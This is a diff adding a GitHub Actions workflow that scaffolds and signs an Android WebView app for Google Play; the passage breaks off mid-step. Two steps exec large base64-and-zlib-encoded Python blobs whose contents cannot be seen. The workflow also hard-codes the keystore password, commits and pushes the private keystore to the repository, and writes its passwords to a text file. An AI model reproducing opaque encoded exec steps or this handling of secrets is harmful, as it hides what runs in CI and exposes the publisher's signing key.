@@ -1,0 +1,189 @@
+name: Build Google Play AAB
+
+on:
+  workflow_dispatch:
+    inputs:
+      app_name:
+        description: 'Application Display Name'
+        required: true
+        default: 'Bit Smithery'
+      package_id:
+        description: 'Android Package ID'
+        required: true
+        default: 'com.erik.mygame'
+      version_code:
+        description: 'Version Code Integer'
+        required: true
+        default: '1'
+      version_name:
+        description: 'Version Name String'
+        required: true
+        default: '1.0.0'
+      target_sdk:
+        description: 'Target & Compile Android SDK API Level'
+        required: false
+        default: '36'
+      min_sdk:
+        description: 'Minimum Android SDK API Level'
+        required: false
+        default: '24'
+      build_format:
+        description: 'Build Output Format (both, aab, apk)'
+        required: false
+        default: 'both'
+      html_base64:
+        description: 'Web Asset Payload'
+        required: false
+        default: 'STAGED_IN_REPO'
+
+permissions:
+  contents: write
+  actions: write
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout repository
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+
+      - name: Install Gradle 8.9
+        run: |
+          curl -sLO https://services.gradle.org/distributions/gradle-8.9-bin.zip
+          unzip -q gradle-8.9-bin.zip
+          echo "$PWD/gradle-8.9/bin" >> $GITHUB_PATH
+
+      - name: Scaffold Android WebView Project & SDK Licenses
+        env:
+          INPUT_APP_NAME: ${{ github.event.inputs.app_name }}
+          INPUT_PACKAGE_ID: ${{ github.event.inputs.package_id }}
+          INPUT_VERSION_CODE: ${{ github.event.inputs.version_code }}
+          INPUT_VERSION_NAME: ${{ github.event.inputs.version_name }}
+          INPUT_TARGET_SDK: ${{ github.event.inputs.target_sdk || '36' }}
+          INPUT_MIN_SDK: ${{ github.event.inputs.min_sdk || '24' }}
+        run: |
+          python3 -c "import zlib,base64; exec(zlib.decompress(base64.b64decode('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')).decode('utf-8'))"
+          yes | ${ANDROID_HOME}/cmdline-tools/latest/bin/sdkmanager --licenses >/dev/null 2>&1 || true
+          ${ANDROID_HOME}/cmdline-tools/latest/bin/sdkmanager "platforms;android-${INPUT_TARGET_SDK:-36}" >/dev/null 2>&1 || true
+
+      - name: Stage Web Assets & Bake App Name
+        env:
+          INPUT_APP_NAME: ${{ github.event.inputs.app_name }}
+          INPUT_HTML_BASE64: ${{ github.event.inputs.html_base64 }}
+        run: |
+          if [ -f uploaded_asset.bin ]; then
+            if file uploaded_asset.bin | grep -qi "Zip archive"; then
+              unzip -o uploaded_asset.bin -d app/src/main/assets/web/
+            else
+              cp uploaded_asset.bin app/src/main/assets/web/index.html
+            fi
+          elif [ -n "$INPUT_HTML_BASE64" ] && [ "$INPUT_HTML_BASE64" != "STAGED_IN_REPO" ]; then
+            echo "$INPUT_HTML_BASE64" | base64 --decode > uploaded_asset.bin
+            if file uploaded_asset.bin | grep -qi "Zip archive"; then
+              unzip -o uploaded_asset.bin -d app/src/main/assets/web/
+            else
+              cp uploaded_asset.bin app/src/main/assets/web/index.html
+            fi
+          elif [ -f index.html ]; then
+            cp index.html app/src/main/assets/web/index.html
+          fi
+          python3 -c "import zlib,base64; exec(zlib.decompress(base64.b64decode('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')).decode('utf-8'))"
+          cat app/src/main/res/values/strings.xml
+          ls -lh app/src/main/assets/web/
+
+      - name: Generate or Reuse Persistent Keystore (.jks) & Export .PEM
+        run: |
+          mkdir -p signing
+          if [ -f signing/release-key.jks ]; then
+            echo "Reusing existing persistent upload keystore from repository (signing/release-key.jks)..."
+            cp signing/release-key.jks release.keystore
+            cp signing/release-key.jks release-key.jks
+          elif [ -f release.keystore ]; then
+            cp release.keystore release-key.jks
+            cp release.keystore signing/release-key.jks
+          else
+            echo "Generating new 2048-bit RSA Upload Keystore (release-key.jks)..."
+            keytool -genkeypair -v -noprompt \
+              -keystore release-key.jks \
+              -alias upload \
+              -keyalg RSA -keysize 2048 \
+              -validity 10000 \
+              -storepass storepass123 \
+              -keypass storepass123 \
+              -dname "CN=Publisher, OU=Mobile, O=Creator, L=City, ST=State, C=US"
+            cp release-key.jks release.keystore
+            cp release-key.jks signing/release-key.jks
+          fi
+          echo "Exporting RFC-compliant upload_certificate.pem for Google Play Key Reset..."
+          keytool -export -rfc \
+            -keystore release-key.jks \
+            -alias upload \
+            -file upload_certificate.pem \
+            -storepass storepass123
+          cp upload_certificate.pem signing/upload_certificate.pem
+          git config user.name "PlayBundle Studio Bot"
+          git config user.email "bot@playbundlestudio.local"
+          git add signing/release-key.jks signing/upload_certificate.pem
+          if ! git diff --cached --quiet; then
+            git commit -m "Persist official Google Play upload keystore (.jks) and reset certificate (.pem)" || true
+            git push || true
+          fi
+          echo "=== PlayBundle Studio Upload Keystore (.jks & .pem) Details ===" > keystore-info.txt
+          echo "Keystore File: release-key.jks" >> keystore-info.txt
+          echo "PEM Certificate (For Google Play Key Reset): upload_certificate.pem" >> keystore-info.txt
+          echo "Keystore Password: storepass123" >> keystore-info.txt
+          echo "Key Alias: upload" >> keystore-info.txt
+          echo "Key Password: storepass123" >> keystore-info.txt
+          echo "" >> keystore-info.txt
+          echo "=== Certificate Fingerprints (SHA-1 & SHA-256) ===" >> keystore-info.txt
+          keytool -list -v -keystore release-key.jks -storepass storepass123 >> keystore-info.txt || true
+
+      - name: Build Signed Android App Bundle (.aab) & APK (.apk)
+        env:
+          INPUT_BUILD_FORMAT: ${{ github.event.inputs.build_format || 'both' }}
+        run: |
+          BUILD_FMT=$(python3 -c 'import json,os; cfg=json.load(open("build_config.json")) if os.path.exists("build_config.json") else {}; print(str(cfg.get("build_format") or os.environ.get("INPUT_BUILD_FORMAT") or "both").lower())')
+          echo "Building Android output format: $BUILD_FMT"
+          if [ "$BUILD_FMT" = "aab" ]; then
+            gradle bundleRelease --no-daemon --stacktrace
+          elif [ "$BUILD_FMT" = "apk" ]; then
+            gradle assembleRelease --no-daemon --stacktrace
+          else
+            gradle bundleRelease assembleRelease --no-daemon --stacktrace
+          fi
+
+      - name: Stage Final Output Files (.aab + .apk + .jks + .pem + credentials)
+        run: |
+          mkdir -p bundle-output dist
+          if ls app/build/outputs/bundle/release/*.aab >/dev/null 2>&1; then
+            cp app/build/outputs/bundle/release/*.aab bundle-output/app-release.aab
